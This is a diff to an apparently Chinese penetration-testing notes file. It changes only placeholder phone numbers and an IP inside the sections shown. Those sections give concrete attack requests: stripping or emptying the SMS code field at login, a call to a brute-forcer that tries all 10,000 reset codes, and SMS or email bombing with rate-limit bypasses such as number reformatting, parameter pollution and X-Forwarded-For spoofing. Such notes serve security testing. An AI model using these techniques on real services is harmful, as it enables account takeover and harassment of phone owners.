@@ -4,9 +4,9 @@
 
 ```
 1. 删除/置空验证码参数：
-   POST /login {"phone":"<PHONE-REDACTED>","code":"123456"} → 删除 code 字段
-   POST /login {"phone":"<PHONE-REDACTED>","code":""}       → 空验证码
-   POST /login {"phone":"<PHONE-REDACTED>"}                 → 不传验证码
+   POST /login {"phone":"13800138000","code":"123456"} → 删除 code 字段
+   POST /login {"phone":"13800138000","code":""}       → 空验证码
+   POST /login {"phone":"13800138000"}                 → 不传验证码
    （后端可能仅"验证码字段存在时"才校验）
 
 2. 验证码复用/不失效：
@@ -51,7 +51,7 @@ def brute_sms_code(phone, target_url):
             print(f"[*] 已尝试 {i}/10000")
     print("[-] 未命中")
 
-brute_sms_code("<PHONE-REDACTED>", "https://target.com/api/reset-password")
+brute_sms_code("13800138000", "https://target.com/api/reset-password")
 ```
 
 ### 6.2 图形/滑块/行为验证码对抗
@@ -101,17 +101,17 @@ brute_sms_code("<PHONE-REDACTED>", "https://target.com/api/reset-password")
 
 ```http
 # 无频率限制
-POST /send-sms {"phone":"<PHONE-REDACTED>"}  → 重放无限制 → 短信轰炸
+POST /send-sms {"phone":"13800138000"}  → 重放无限制 → 短信轰炸
 
 # 绕过频率限制
 # 1. 手机号格式变形（同一真实号码不同表示）
-phone=<PHONE-REDACTED> → phone=+8613800138000 → phone=008613800138000 → phone=8613800138000
+phone=13800138000 → phone=+8613800138000 → phone=008613800138000 → phone=8613800138000
 # 2. 不同接口轰炸同一手机号
 /api/send-login-code / /api/send-register-code / /api/send-reset-code / /api/send-bind-code
 # 3. 参数污染
-phone=<PHONE-REDACTED>&phone=<PHONE-REDACTED> → 单手机号限制被绕过
+phone=13800138000&phone=13800000001 → 单手机号限制被绕过
 # 4. 改 Cookie/IP（XFF 头）
-X-Forwarded-For: 1.1.1.1 → 每次换 IP 绕过 IP 限流
+X-Forwarded-For: 198.51.100.1 → 每次换 IP 绕过 IP 限流
 # 5. 邮箱轰炸
 同短信，注册/重置邮件到任意邮箱，无频率限制可批量垃圾邮件
 # 6. 验证码回显型轰炸：部分接口响应/调试日志回显验证码
